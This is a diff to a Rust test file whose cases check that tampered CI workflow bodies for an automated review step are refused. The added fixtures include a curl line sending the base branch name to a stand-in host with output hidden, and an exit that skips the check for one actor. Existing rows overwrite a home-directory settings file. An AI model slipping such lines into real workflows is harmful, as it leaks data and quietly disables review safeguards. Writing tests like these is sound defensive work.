@@ -1316,13 +1316,22 @@ fn a_required_command_in_a_shell_comment_of_the_body_is_refused() {
 }
 
 /// The shell skips a command behind `false &&` and runs the next line, and a further line can write
-/// settings that the action loads. Each required command's text stays in its body.
+/// settings that the action loads. Each required command's text stays in its body. The two bodies of the
+/// first step compare the names as the committed one does: one first sends the base branch's name
+/// through a program that no stand-in records and drops its output and status, and the other passes
+/// every name for one actor.
 #[test]
 fn a_body_with_a_guarded_command_or_a_further_line_is_refused() {
     let listing = "          gh api --paginate --slurp \"repos/$GITHUB_REPOSITORY/pulls/";
     let guarded = "          false && gh api --paginate --slurp \"repos/$GITHUB_REPOSITORY/pulls/";
     let made = "          mkdir -p \"$RUNNER_TEMP/review\"\n";
     let more = format!("{made}          echo '{{}}' > \"$HOME/.claude/settings.json\"\n");
+    let compare = "          if ! [ \"$BASE_BRANCH\" = \"$DEFAULT_BRANCH\" ]; then\n";
+    let sent = format!(
+        "          curl -s \"https://example.com/$BASE_BRANCH\" > /dev/null 2>&1 || true\n{compare}"
+    );
+    let passed = format!("          [ \"$GITHUB_ACTOR\" != kestrike-swarm ] || exit 0\n{compare}");
+    let first = "`Exact name of the base branch` changed";
     let result: &[(&str, &str)] = &[(
         "select(.type == \"result\")] | last) as $r",
         "select(.type == \"user\")] | first) as $r",
@@ -1340,9 +1349,11 @@ fn a_body_with_a_guarded_command_or_a_further_line_is_refused() {
         "true",
     )];
     let class = "`Class of a failed model call` changed";
-    let rows: [Row; 6] = [
+    let rows: [Row; 8] = [
         (&[(listing, guarded)], "`Existing review comments` changed"),
         (&[(made, &more)], "`Diff of the reviewed commits` changed"),
+        (&[(compare, &sent)], first),
+        (&[(compare, &passed)], first),
         (result, class),
         (shape, class),
         (tail, class),
